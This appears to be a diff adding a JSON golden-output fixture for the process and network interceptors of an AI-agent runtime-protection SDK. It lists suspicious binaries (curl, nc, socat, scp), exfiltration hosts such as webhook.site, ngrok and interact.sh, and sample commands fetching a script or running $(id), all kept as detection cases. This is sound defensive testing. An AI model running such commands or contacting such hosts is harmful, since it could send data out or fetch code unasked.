@@ -1,0 +1,2591 @@
+{
+  "group": "interceptors",
+  "tsSources": {
+    "sdk/typescript/src/arp/engine/event-engine.ts": "a770509c5614d06f4b74b7d06cf82b7ceaafcfe523c6c889fb33272e9f93ce0c",
+    "sdk/typescript/src/arp/engine/correlation.ts": "57ee3af457db4a5aaaf249a735ff491c62e59956d6b1b896b722f0db53281b41",
+    "sdk/typescript/src/arp/interceptors/process.ts": "89483d916ca19381e2e9ba7e56076c5d49a05c1bd699e41422dbf53cf2777669",
+    "sdk/typescript/src/arp/interceptors/network.ts": "33c4bd84223067cfe8cb46a78c096d435f1f2c616a7ae5b46d98ba311a933ba2",
+    "sdk/typescript/src/arp/interceptors/filesystem.ts": "5d3baf454ceb7989f10f2e2fe87ec4c4ea2be469f3d57c0636e691d12fa1321e"
+  },
+  "cases": {
+    "process-a-plain-spawn-is-normal": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted process spawn: ls -la /tmp",
+              "data": {
+                "binary": "ls",
+                "command": "ls -la /tmp",
+                "args": [
+                  "-la",
+                  "/tmp"
+                ],
+                "intercepted": true,
+                "suspicious": false
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        }
+      ]
+    },
+    "process-a-suspicious-binary-by-path-is-a-high-violation": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: curl — /usr/bin/curl -s https://example.com",
+              "data": {
+                "binary": "curl",
+                "command": "/usr/bin/curl -s https://example.com",
+                "args": [
+                  "-s",
+                  "https://example.com"
+                ],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted suspicious binary: curl — /usr/bin/curl -s https://example.com (not carried out: no enforcement executor is attached)",
+              "eventIndex": 0
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: python3 — python3 -c print(1)",
+              "data": {
+                "binary": "python3",
+                "command": "python3 -c print(1)",
+                "args": [
+                  "-c",
+                  "print(1)"
+                ],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted suspicious binary: python3 — python3 -c print(1) (not carried out: no enforcement executor is attached)",
+              "eventIndex": 1
+            }
+          ]
+        }
+      ]
+    },
+    "process-every-suspicious-binary": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: curl — curl",
+              "data": {
+                "binary": "curl",
+                "command": "curl",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: wget — wget",
+              "data": {
+                "binary": "wget",
+                "command": "wget",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 2,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: nc — nc",
+              "data": {
+                "binary": "nc",
+                "command": "nc",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 3,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: ncat — ncat",
+              "data": {
+                "binary": "ncat",
+                "command": "ncat",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 4,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: nmap — nmap",
+              "data": {
+                "binary": "nmap",
+                "command": "nmap",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 5,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: ssh — ssh",
+              "data": {
+                "binary": "ssh",
+                "command": "ssh",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 6,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: scp — scp",
+              "data": {
+                "binary": "scp",
+                "command": "scp",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 7,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: python — python",
+              "data": {
+                "binary": "python",
+                "command": "python",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 8,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: python3 — python3",
+              "data": {
+                "binary": "python3",
+                "command": "python3",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 9,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: perl — perl",
+              "data": {
+                "binary": "perl",
+                "command": "perl",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 10,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: ruby — ruby",
+              "data": {
+                "binary": "ruby",
+                "command": "ruby",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 11,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: base64 — base64",
+              "data": {
+                "binary": "base64",
+                "command": "base64",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 12,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: socat — socat",
+              "data": {
+                "binary": "socat",
+                "command": "socat",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 13,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: telnet — telnet",
+              "data": {
+                "binary": "telnet",
+                "command": "telnet",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 14,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: ftp — ftp",
+              "data": {
+                "binary": "ftp",
+                "command": "ftp",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 15,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: rsync — rsync",
+              "data": {
+                "binary": "rsync",
+                "command": "rsync",
+                "args": [],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 16,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted process spawn: curlx",
+              "data": {
+                "binary": "curlx",
+                "command": "curlx",
+                "args": [],
+                "intercepted": true,
+                "suspicious": false
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 17,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted process spawn: Curl",
+              "data": {
+                "binary": "Curl",
+                "command": "Curl",
+                "args": [],
+                "intercepted": true,
+                "suspicious": false
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        }
+      ]
+    },
+    "process-a-command-string-without-arguments-is-one-binary-name": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted process spawn: nc -l 4444",
+              "data": {
+                "binary": "nc -l 4444",
+                "command": "nc -l 4444",
+                "args": [],
+                "intercepted": true,
+                "suspicious": false
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        }
+      ]
+    },
+    "process-a-shell-command-is-an-exec": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted exec: ls -la | grep x",
+              "data": {
+                "binary": "ls",
+                "command": "ls -la | grep x",
+                "intercepted": true,
+                "suspicious": false,
+                "adversarialPipeline": false,
+                "subcommandCount": 2
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted exec: ls -la | grep x",
+              "data": {
+                "binary": "ls",
+                "command": "ls -la | grep x",
+                "intercepted": true,
+                "suspicious": false,
+                "adversarialPipeline": false,
+                "subcommandCount": 2
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        }
+      ]
+    },
+    "process-a-suspicious-exec-with-surrounding-whitespace": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious exec: wget --   /usr/local/bin/wget\thttp://x.example/y.sh -O- ",
+              "data": {
+                "binary": "wget",
+                "command": "  /usr/local/bin/wget\thttp://x.example/y.sh -O- ",
+                "intercepted": true,
+                "suspicious": true,
+                "adversarialPipeline": false,
+                "subcommandCount": 1
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted suspicious exec: wget --   /usr/local/bin/wget\thttp://x.example/y.sh -O-  (not carried out: no enforcement executor is attached)",
+              "eventIndex": 0
+            }
+          ]
+        }
+      ]
+    },
+    "process-an-empty-exec": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted exec: ",
+              "data": {
+                "binary": "",
+                "command": "",
+                "intercepted": true,
+                "suspicious": false,
+                "adversarialPipeline": false,
+                "subcommandCount": 1
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        }
+      ]
+    },
+    "process-an-adversarial-pipeline-is-a-critical-threat": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Adversarial command pipeline detected: 11 subcommands (max 10)",
+              "data": {
+                "binary": "a;",
+                "command": "a; b; c; d; e; f; g; h; i; j; k",
+                "intercepted": true,
+                "suspicious": false,
+                "adversarialPipeline": true,
+                "subcommandCount": 11,
+                "_llmReviewRequested": true,
+                "_initialAction": "kill",
+                "_matchedRule": "critical-threat"
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "kill",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"critical-threat\" matched: Adversarial command pipeline detected: 11 subcommands (max 10) (not carried out: no enforcement executor is attached)",
+              "eventIndex": 0
+            }
+          ]
+        }
+      ]
+    },
+    "process-ten-subcommands-are-not-adversarial": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted exec: a|b|c|d|e|f|g|h|i|j",
+              "data": {
+                "binary": "a|b|c|d|e|f|g|h|i|j",
+                "command": "a|b|c|d|e|f|g|h|i|j",
+                "intercepted": true,
+                "suspicious": false,
+                "adversarialPipeline": false,
+                "subcommandCount": 10
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        }
+      ]
+    },
+    "process-every-shell-operator-is-counted": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious exec: curl -- curl x $(id) `whoami` && echo || true; base64 & wait",
+              "data": {
+                "binary": "curl",
+                "command": "curl x $(id) `whoami` && echo || true; base64 & wait",
+                "intercepted": true,
+                "suspicious": true,
+                "adversarialPipeline": false,
+                "subcommandCount": 10
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted suspicious exec: curl -- curl x $(id) `whoami` && echo || true; base64 & wait (not carried out: no enforcement executor is attached)",
+              "eventIndex": 0
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Adversarial command pipeline detected: 11 subcommands (max 10)",
+              "data": {
+                "binary": "curl",
+                "command": "curl $(a) $(b) $(c) $(d) $(e) $(f) $(g) $(h) $(i) $(j)",
+                "intercepted": true,
+                "suspicious": true,
+                "adversarialPipeline": true,
+                "subcommandCount": 11,
+                "_llmReviewRequested": true,
+                "_initialAction": "kill",
+                "_matchedRule": "critical-threat"
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "kill",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"critical-threat\" matched: Adversarial command pipeline detected: 11 subcommands (max 10) (not carried out: no enforcement executor is attached)",
+              "eventIndex": 1
+            }
+          ]
+        }
+      ]
+    },
+    "process-long-commands-are-cut-to-100-characters-in-the-description": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted exec: echo The quick brown fox jumps over the lazy dog and keeps on running far beyond the hundredth chara",
+              "data": {
+                "binary": "echo",
+                "command": "echo The quick brown fox jumps over the lazy dog and keeps on running far beyond the hundredth character of this line",
+                "intercepted": true,
+                "suspicious": false,
+                "adversarialPipeline": false,
+                "subcommandCount": 1
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious binary: scp — scp -r /home/agent/projects/a-rather-long-directory-name/with/more/levels/below/it user@backup.examp",
+              "data": {
+                "binary": "scp",
+                "command": "scp -r /home/agent/projects/a-rather-long-directory-name/with/more/levels/below/it user@backup.example:/var/backups/agent/",
+                "args": [
+                  "-r",
+                  "/home/agent/projects/a-rather-long-directory-name/with/more/levels/below/it",
+                  "user@backup.example:/var/backups/agent/"
+                ],
+                "intercepted": true,
+                "suspicious": true
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted suspicious binary: scp — scp -r /home/agent/projects/a-rather-long-directory-name/with/more/levels/below/it user@backup.examp (not carried out: no enforcement executor is attached)",
+              "eventIndex": 1
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 2,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious exec: ssh -- ssh backup.example 'tar czf - /home/agent/projects/a-rather-long-directory-name/with/more/levels' > ",
+              "data": {
+                "binary": "ssh",
+                "command": "ssh backup.example 'tar czf - /home/agent/projects/a-rather-long-directory-name/with/more/levels' > out.tgz",
+                "intercepted": true,
+                "suspicious": true,
+                "adversarialPipeline": false,
+                "subcommandCount": 1
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted suspicious exec: ssh -- ssh backup.example 'tar czf - /home/agent/projects/a-rather-long-directory-name/with/more/levels' >  (not carried out: no enforcement executor is attached)",
+              "eventIndex": 2
+            }
+          ]
+        }
+      ]
+    },
+    "network-any-host-is-allowed-without-an-allow-list": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted outbound connection: api.example.com:443",
+              "data": {
+                "remoteAddr": "api.example.com",
+                "remotePort": 443,
+                "allowed": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted outbound connection: 10.0.0.5:8080",
+              "data": {
+                "remoteAddr": "10.0.0.5",
+                "remotePort": 8080,
+                "allowed": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        }
+      ]
+    },
+    "network-a-suspicious-host-is-a-critical-threat": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: abc.webhook.site:443",
+              "data": {
+                "remoteAddr": "abc.webhook.site",
+                "remotePort": 443,
+                "intercepted": true,
+                "_llmReviewRequested": true,
+                "_initialAction": "kill",
+                "_matchedRule": "critical-threat"
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "kill",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"critical-threat\" matched: Intercepted connection to suspicious host: abc.webhook.site:443 (not carried out: no enforcement executor is attached)",
+              "eventIndex": 0
+            }
+          ]
+        }
+      ]
+    },
+    "network-every-suspicious-host-is-a-substring-match": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: webhook.site:443",
+              "data": {
+                "remoteAddr": "webhook.site",
+                "remotePort": 443,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: x.requestbin.net:443",
+              "data": {
+                "remoteAddr": "x.requestbin.net",
+                "remotePort": 443,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 2,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: a1b2.ngrok.io:443",
+              "data": {
+                "remoteAddr": "a1b2.ngrok.io",
+                "remotePort": 443,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 3,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: eo1.m.pipedream.net:443",
+              "data": {
+                "remoteAddr": "eo1.m.pipedream.net",
+                "remotePort": 443,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 4,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: hookbin.com:80",
+              "data": {
+                "remoteAddr": "hookbin.com",
+                "remotePort": 80,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 5,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: x.burpcollaborator.net:80",
+              "data": {
+                "remoteAddr": "x.burpcollaborator.net",
+                "remotePort": 80,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 6,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: x.interact.sh:80",
+              "data": {
+                "remoteAddr": "x.interact.sh",
+                "remotePort": 80,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 7,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: x.oastify.com:80",
+              "data": {
+                "remoteAddr": "x.oastify.com",
+                "remotePort": 80,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 8,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: pastebin.com:443",
+              "data": {
+                "remoteAddr": "pastebin.com",
+                "remotePort": 443,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 9,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: transfer.sh:443",
+              "data": {
+                "remoteAddr": "transfer.sh",
+                "remotePort": 443,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 10,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: example.com.webhook.site:443",
+              "data": {
+                "remoteAddr": "example.com.webhook.site",
+                "remotePort": 443,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 11,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: Webhook.Site:443",
+              "data": {
+                "remoteAddr": "Webhook.Site",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        }
+      ]
+    },
+    "network-an-allow-list-admits-the-host-and-its-subdomains": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted outbound connection: example.com:443",
+              "data": {
+                "remoteAddr": "example.com",
+                "remotePort": 443,
+                "allowed": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted outbound connection: api.example.com:443",
+              "data": {
+                "remoteAddr": "api.example.com",
+                "remotePort": 443,
+                "allowed": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 2,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: badexample.com:443",
+              "data": {
+                "remoteAddr": "badexample.com",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 3,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: example.com.evil.net:443",
+              "data": {
+                "remoteAddr": "example.com.evil.net",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 4,
